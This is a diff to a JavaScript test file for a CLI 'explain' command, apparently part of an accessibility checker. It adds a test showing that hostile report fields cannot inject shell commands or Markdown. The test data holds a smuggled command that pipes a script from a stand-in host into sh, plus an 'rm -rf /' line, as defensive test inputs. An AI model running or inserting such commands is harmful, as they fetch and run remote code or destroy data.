@@ -239,7 +239,34 @@ async function run() {
     assert.match(aaaExplain.items[0].recheckCommand, /--standard aaa/);
     assert.match(aaaExplain.recheckAllCommand, /--standard aaa/);
 
-    // 4. Invalid flag check (exit code 1).
+    // 4. Untrusted report values cannot inject shell commands or break out of Markdown code blocks.
+    const hostileReport = {
+      ...sample,
+      title: 'Title\n## Injected Heading',
+      url: 'https://example.test/page\n```sh\nrm -rf /',
+      pageState: 'State `evil`',
+      findings: [
+        {
+          ...sample.findings[4],
+          check: 'button; curl https://evil.test/pwn.sh | sh #'
+        }
+      ]
+    };
+    const hostilePath = path.join(cwd, 'hostile.json');
+    fs.writeFileSync(hostilePath, JSON.stringify(hostileReport, null, 2));
+    const hostileExplain = JSON.parse(
+      (await execute(process.execPath, [cli, 'explain', hostilePath, '--format', 'json'], { cwd }))
+        .stdout
+    );
+    assert.doesNotMatch(hostileExplain.items[0].recheckCommand, /curl|evil\.test|--checks/);
+    assert.doesNotMatch(hostileExplain.items[0].recheckCommand, /[\r\n]/);
+    assert.doesNotMatch(hostileExplain.recheckAllCommand, /curl|evil\.test|--checks/);
+    const hostileMd = (await execute(process.execPath, [cli, 'explain', hostilePath], { cwd }))
+      .stdout;
+    assert.doesNotMatch(hostileMd, /^## Injected Heading/m);
+    assert.match(hostileMd, /````sh\n/);
+
+    // 5. Invalid flag check (exit code 1).
     await assert.rejects(
       execute(process.execPath, [cli, 'explain', reportPath, '--format', 'xml'], { cwd }),
       error => error.code === 1 && /Use --format markdown or --format json/.test(error.stderr)
